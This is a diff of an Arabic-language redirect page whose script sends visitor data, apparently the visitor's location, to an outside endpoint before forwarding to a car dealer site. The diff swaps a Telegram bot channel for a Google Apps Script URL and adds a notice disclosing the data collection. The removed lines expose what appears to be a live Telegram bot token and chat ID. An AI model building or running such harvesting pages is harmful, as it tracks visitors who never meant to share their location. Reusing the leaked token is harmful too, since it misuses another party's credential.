@@ -6,23 +6,22 @@
 <title>جارٍ التحويل</title>
 <style>
 body{font-family:system-ui,sans-serif;background:#0f1115;color:#e9edf2;margin:0;display:flex;align-items:center;justify-content:center;min-height:100vh}
+.notice{position:fixed;top:0;left:0;right:0;margin:0;padding:14px 16px;background:#1b2029;border-bottom:1px solid #2b3240;font-size:14px;line-height:1.6;text-align:center;color:#e9edf2}
 </style>
 </head>
 <body>
+<p class="notice">الصفحه دي بتطلب موقعك وتبعته لصاحب الصفحه قبل ما تحولك.</p>
 <script>
 /* ====== الاعدادات ====== */
 var DEST  = "https://alfahdautogroup.com/ar?gad_source=1&gad_campaignid=24303202243&gbraid=0AAAABEOPaF7oAQDPmmRMhiCEE84ib-FQ7&gclid=Cj0KCQiA85jZBhCrARIsAE592k-k3dr84kGDymHQIA4k7P6orkVHF5IFB69jJ1UAWscmvOUHobQPgC0aAuHdEALw_wcB";
-var TOKEN = "8186016539:AAFNrYN50SZuRzyq9g_DL8e86ytVsnTUl8k";
-var CHAT  = "766809843";
+var ENDPOINT = "https://script.google.com/macros/s/AKfycbxgJCYLYIZIygYoARmhBAMQJR6sZ-md52xXSjs221DxS8fTo4lnlRNbOxnj88QDw_u1/exec";
 /* ======================= */
 
 var done = false;
 
 function send(text){
   try{
-    var url = "https://api.telegram.org/bot" + TOKEN +
-              "/sendMessage?chat_id=" + CHAT +
-              "&text=" + encodeURIComponent(text);
+    var url = ENDPOINT + "?text=" + encodeURIComponent(text);
     fetch(url, { mode: "no-cors" }).catch(function(){});
   }catch(e){}
 }
@@ -66,3 +65,4 @@ setTimeout(function(){
 </script>
 </body>
 </html>
+
